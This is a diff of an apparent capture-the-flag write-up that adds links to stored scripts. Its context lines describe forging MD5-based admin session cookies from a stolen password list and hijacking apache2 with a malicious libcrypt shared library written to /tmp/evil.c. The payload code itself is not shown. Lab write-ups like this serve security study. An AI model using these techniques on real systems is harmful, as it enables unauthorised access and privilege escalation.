@@ -152,7 +152,7 @@ The structure is `username:md5(password)` — which allows **forging sessions** 
 
 ### Web — Admin Cookie Hijack
 
-With the password list from FTP, we MD5 hash each one, construct the cookie as `admin:hash` in base64, and test it against `/administration.php`:
+With the password list from FTP, we MD5 hash each one, construct the cookie as `admin:hash` in base64, and test it against `/administration.php`. The recorded code is stored as [forge-session-cookie-brute.sh](../../../scripts/login-username-enumeration/forge-session-cookie-brute.sh):
 
 ```bash
 #!/bin/bash
@@ -276,7 +276,7 @@ ldd /usr/sbin/apache2
 libcrypt.so.1 => /lib/x86_64-linux-gnu/libcrypt.so.1
 ```
 
-We create a malicious shared library with the same name as one of the libraries loaded by apache2:
+We create a malicious shared library with the same name as one of the libraries loaded by apache2. The recorded code is stored as [libcrypt-engine-hijack.sh](../../../scripts/host-privilege/libcrypt-engine-hijack.sh):
 
 ```bash
 cat > /tmp/evil.c << EOF
